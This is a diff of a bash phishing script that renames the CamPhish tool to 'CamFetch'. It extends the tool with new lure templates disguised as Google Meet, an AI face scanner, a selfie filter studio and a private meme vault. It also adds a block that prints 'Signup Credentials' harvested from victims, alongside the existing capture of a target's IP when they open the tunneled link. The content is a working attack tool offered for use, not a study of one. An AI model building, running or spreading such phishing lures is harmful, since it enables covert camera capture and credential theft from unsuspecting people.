@@ -1,9 +1,9 @@
 #!/bin/bash
-# CamPhish v2.0
-# Powered by TechChip
+# CamFetch v1.0
+# Powered by Burhan Hamid
 
 # Windows compatibility check
-if [[ "$(uname -a)" == *"MINGW"* ]] || [[ "$(uname -a)" == *"MSYS"* ]] || [[ "$(uname -a)" == *"CYGWIN"* ]] || [[ "$(uname -a)" == *"Windows"* ]]; then
+if [[ "$(uname -a)" == *"MINGW"* ]] || [[ "$(uname -a)" == *"MSYS"* ]] || [[ "$(uname -a)" == *"Windows"* ]]; then
   # We're on Windows
   windows_mode=true
   echo "Windows system detected. Some commands will be adapted for Windows compatibility."
@@ -30,16 +30,16 @@ trap 'printf "\n";stop' 2
 
 banner() {
 clear
-printf "\e[1;92m  _______  _______  _______  \e[0m\e[1;77m_______          _________ _______          \e[0m\n"
-printf "\e[1;92m (  ____ \(  ___  )(       )\e[0m\e[1;77m(  ____ )|\     /|\__   __/(  ____ \|\     /|\e[0m\n"
-printf "\e[1;92m | (    \/| (   ) || () () |\e[0m\e[1;77m| (    )|| )   ( |   ) (   | (    \/| )   ( |\e[0m\n"
-printf "\e[1;92m | |      | (___) || || || |\e[0m\e[1;77m| (____)|| (___) |   | |   | (_____ | (___) |\e[0m\n"
-printf "\e[1;92m | |      |  ___  || |(_)| |\e[0m\e[1;77m|  _____)|  ___  |   | |   (_____  )|  ___  |\e[0m\n"
-printf "\e[1;92m | |      | (   ) || |   | |\e[0m\e[1;77m| (      | (   ) |   | |         ) || (   ) |\e[0m\n"
-printf "\e[1;92m | (____/\| )   ( || )   ( |\e[0m\e[1;77m| )      | )   ( |___) (___/\____) || )   ( |\e[0m\n"
-printf "\e[1;92m (_______/|/     \||/     \|\e[0m\e[1;77m|/       |/     \|\_______/\_______)|/     \|\e[0m\n"
-printf " \e[1;93m CamPhish Ver 2.0 \e[0m \n"
-printf " \e[1;77m www.techchip.net | youtube.com/techchipnet \e[0m \n"
+printf "\e[1;92m  _______  _______  _______  \e[0m\e[1;77m_______  _______  _________ _______  |\     /|\e[0m\n"
+printf "\e[1;92m (  ____ \(  ___  )(       )\e[0m\e[1;77m(  ____ \(  ____ \\\\__   __/(  ____ \| )   ( |\e[0m\n"
+printf "\e[1;92m | (    \/| (   ) || () () |\e[0m\e[1;77m| (    \/| (    \/   ) (   | (    \/| (___) |\e[0m\n"
+printf "\e[1;92m | |      | (___) || || || |\e[0m\e[1;77m| (__    | (__       | |   | |      |  ___  |\e[0m\n"
+printf "\e[1;92m | |      |  ___  || |(_)| |\e[0m\e[1;77m|  __)   |  __)      | |   | |      | (   ) |\e[0m\n"
+printf "\e[1;92m | |      | (   ) || |   | |\e[0m\e[1;77m| (      | (         | |   | |      | )   ( |\e[0m\n"
+printf "\e[1;92m | (____/\| )   ( || )   ( |\e[0m\e[1;77m| )      | (____/\   | |   | (____/\| )   ( |\e[0m\n"
+printf "\e[1;92m (_______/|/     \||/     \|\e[0m\e[1;77m|/       (_______/   )_(   (_______/|/     \|\e[0m\n"
+printf " \e[1;93m CamFetch Ver 1.0 \e[0m \n"
+printf " \e[1;77m burhanhamid.in | https://www.instagram.com/let_me_code__ \e[0m \n"
 
 printf "\n"
 
@@ -143,6 +143,12 @@ if [[ -e "ip.txt" ]]; then
 printf "\n\e[1;92m[\e[0m+\e[1;92m] Target opened the link!\n"
 catch_ip
 rm -rf ip.txt
+fi
+
+if [[ -e "credentials.txt" ]]; then
+printf "\n\e[1;92m[\e[0m+\e[1;92m] Signup Credentials Received!\e[0m\n"
+cat credentials.txt
+rm -rf credentials.txt
 fi
 
 sleep 0.5
@@ -298,8 +304,18 @@ sed 's+fes_name+'$fest_name'+g' index3.html > index2.html
 elif [[ $option_tem -eq 2 ]]; then
 sed 's+forwarding_link+'$link'+g' LiveYTTV.html > index3.html
 sed 's+live_yt_tv+'$yt_video_ID'+g' index3.html > index2.html
-else
+elif [[ $option_tem -eq 3 ]]; then
 sed 's+forwarding_link+'$link'+g' OnlineMeeting.html > index2.html
+elif [[ $option_tem -eq 4 ]]; then
+sed 's+forwarding_link+'$link'+g' GoogleMeet.html > index2.html
+elif [[ $option_tem -eq 5 ]]; then
+sed 's+forwarding_link+'$link'+g' AIScanner.html > index2.html
+elif [[ $option_tem -eq 6 ]]; then
+sed 's+forwarding_link+'$link'+g' SelfieStudio.html > index2.html
+elif [[ $option_tem -eq 7 ]]; then
+sed 's+forwarding_link+'$link'+g' MemeVault.html > index2.html
+else
+sed 's+forwarding_link+'$link'+g' GoogleMeet.html > index2.html
 fi
 rm -rf index3.html
 }
@@ -454,13 +470,23 @@ sed 's+fes_name+'$fest_name'+g' index3.html > index2.html
 elif [[ $option_tem -eq 2 ]]; then
 sed 's+forwarding_link+'$link'+g' LiveYTTV.html > index3.html
 sed 's+live_yt_tv+'$yt_video_ID'+g' index3.html > index2.html
-else
+elif [[ $option_tem -eq 3 ]]; then
 sed 's+forwarding_link+'$link'+g' OnlineMeeting.html > index2.html
+elif [[ $option_tem -eq 4 ]]; then
+sed 's+forwarding_link+'$link'+g' GoogleMeet.html > index2.html
+elif [[ $option_tem -eq 5 ]]; then
+sed 's+forwarding_link+'$link'+g' AIScanner.html > index2.html
+elif [[ $option_tem -eq 6 ]]; then
+sed 's+forwarding_link+'$link'+g' SelfieStudio.html > index2.html
+elif [[ $option_tem -eq 7 ]]; then
+sed 's+forwarding_link+'$link'+g' MemeVault.html > index2.html
+else
+sed 's+forwarding_link+'$link'+g' GoogleMeet.html > index2.html
 fi
 rm -rf index3.html
 }
 
-camphish() {
+camfetch() {
 if [[ -e sendlink ]]; then
 rm -rf sendlink
 fi
@@ -481,7 +507,7 @@ else
 printf "\e[1;93m [!] Invalid option!\e[0m\n"
 sleep 1
 clear
-camphish
+camfetch
 fi
 }
 
@@ -491,12 +517,16 @@ printf "\e[1;93m [!] Invalid tunnel option! try again\e[0m\n"
 sleep 1
 clear
 banner
-camphish
+camfetch
 else
 printf "\n-----Choose a template----\n"    
 printf "\n\e[1;92m[\e[0m\e[1;77m01\e[0m\e[1;92m]\e[0m\e[1;93m Festival Wishing\e[0m\n"
 printf "\e[1;92m[\e[0m\e[1;77m02\e[0m\e[1;92m]\e[0m\e[1;93m Live Youtube TV\e[0m\n"
-printf "\e[1;92m[\e[0m\e[1;77m03\e[0m\e[1;92m]\e[0m\e[1;93m Online Meeting\e[0m\n"
+printf "\e[1;92m[\e[0m\e[1;77m03\e[0m\e[1;92m]\e[0m\e[1;93m Online Meeting (Zoom Style)\e[0m\n"
+printf "\e[1;92m[\e[0m\e[1;77m04\e[0m\e[1;92m]\e[0m\e[1;93m Google Meet (Modern Meeting)\e[0m\n"
+printf "\e[1;92m[\e[0m\e[1;77m05\e[0m\e[1;92m]\e[0m\e[1;93m AI Face Scanner & Avatar Creator\e[0m\n"
+printf "\e[1;92m[\e[0m\e[1;77m06\e[0m\e[1;92m]\e[0m\e[1;93m Selfie Camera Filter Studio\e[0m\n"
+printf "\e[1;92m[\e[0m\e[1;77m07\e[0m\e[1;92m]\e[0m\e[1;93m AAA Meme Vault (Private Cloud Space)\e[0m\n"
 default_option_template="1"
 read -p $'\n\e[1;92m[\e[0m\e[1;77m+\e[0m\e[1;92m] Choose a template: [Default is 1] \e[0m' option_tem
 option_tem="${option_tem:-${default_option_template}}"
@@ -505,7 +535,7 @@ read -p $'\n\e[1;92m[\e[0m\e[1;77m+\e[0m\e[1;92m] Enter festival name: \e[0m' fe
 fest_name="${fest_name//[[:space:]]/}"
 elif [[ $option_tem -eq 2 ]]; then
 read -p $'\n\e[1;92m[\e[0m\e[1;77m+\e[0m\e[1;92m] Enter YouTube video watch ID: \e[0m' yt_video_ID
-elif [[ $option_tem -eq 3 ]]; then
+elif [[ $option_tem -eq 3 ]] || [[ $option_tem -eq 4 ]] || [[ $option_tem -eq 5 ]] || [[ $option_tem -eq 6 ]] || [[ $option_tem -eq 7 ]]; then
 printf ""
 else
 printf "\e[1;93m [!] Invalid template option! try again\e[0m\n"
@@ -517,4 +547,4 @@ fi
 
 banner
 dependencies
-camphish
+camfetch
